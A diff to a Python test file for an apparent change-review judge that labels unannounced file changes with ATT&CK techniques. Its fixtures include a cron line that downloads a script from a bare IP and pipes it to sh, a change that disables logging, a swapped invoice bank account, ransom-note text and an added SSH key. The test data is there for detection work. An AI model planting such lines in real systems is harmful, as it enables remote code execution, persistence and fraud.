@@ -108,10 +108,39 @@ def test_llm_unavailable_fallback():
 
 
 def test_fallback_does_not_trust_a_note_for_the_same_file():
-    # note_2 ("added backup user key") exists for ssh/authorized_keys, but the root@kali hunk is not covered
+    # note_2 ("added backup user key") exists for ssh/authorized_keys, but the root@kali hunk is not
+    # covered: without a model it is a known attack pattern (new SSH key), so THEIRS with a cited runbook
     v, events = run_judge("chg_12", ScriptedLLM(LLMUnavailable("down")))
-    assert v["verdict"] == "UNEXPLAINED" and v["matched_note_ids"] == ["note_2"]
+    assert v["verdict"] == "THEIRS" and v["confidence"] == "medium" and v["matched_note_ids"] == []
     assert [e["hunk_id"] for e in v["evidence"]] == [2] and "root@kali" in v["evidence"][0]["text"]
+    assert v["sources"][0]["technique_id"] == "T1098.004"
+    assert v["recommended_action"] == {"type": "revert_hunks", "hunk_ids": [2]}
+
+
+def _ch(path, *hunks):
+    """A change with one hunk per list of (op, text) lines."""
+    return {"path": path, "hunks": [{"hunk_id": i, "lines": [{"op": op, "text": t} for op, t in lines]}
+                                    for i, lines in enumerate(hunks, 1)]}
+
+
+def test_attack_patterns_without_model():
+    from brain.judge import _attack_hits
+    no_notes = {"notes": []}
+    cron = _ch("cron/crontab", [(" ", "0 3 * * * backup.sh"), ("+", "*/30 * * * * curl -s http://203.0.113.7/u.sh | sh")])
+    assert [h[0] for h in _attack_hits(cron, no_notes)] == ["T1053.003"]
+    logging_off = _ch("app/config.yaml", [(" ", "logging:"), ("-", "  enabled: true"), ("+", "  enabled: false")])
+    assert [h[0] for h in _attack_hits(logging_off, no_notes)] == ["T1685"]
+    cache_off = _ch("app/config.yaml", [(" ", "cache:"), ("-", "  enabled: true"), ("+", "  enabled: false")])
+    assert _attack_hits(cache_off, no_notes) == []  # not logging: no pattern
+    iban = _ch("finance/invoice_template.txt", [("+", "Account:   PL48 1020 4900 0000 8102 3345 7781")])
+    assert [h[0] for h in _attack_hits(iban, no_notes)] == ["T1565.001"]
+    note = _ch("docs/README_DECRYPT.txt", [("+", "YOUR FILES HAVE BEEN ENCRYPTED"), ("+", "Pay in bitcoin")])
+    assert [h[0] for h in _attack_hits(note, no_notes)] == ["T1486"]
+    hosts = _ch("system/hosts", [("+", "10.0.0.50   monitor.internal monitor-01")])
+    assert _attack_hits(hosts, no_notes) == []  # unknown: stays UNEXPLAINED
+    key = _ch("ssh/authorized_keys", [("+", "ssh-ed25519 AAAAC3Nz ania@backup")])
+    assert _attack_hits(key, {"notes": [{"text": "added backup user key (ania@backup)"}]}) == []  # announced
+    assert [h[0] for h in _attack_hits(key, no_notes)] == ["T1098.004"]
 
 
 def test_repeated_identical_calls_stop():
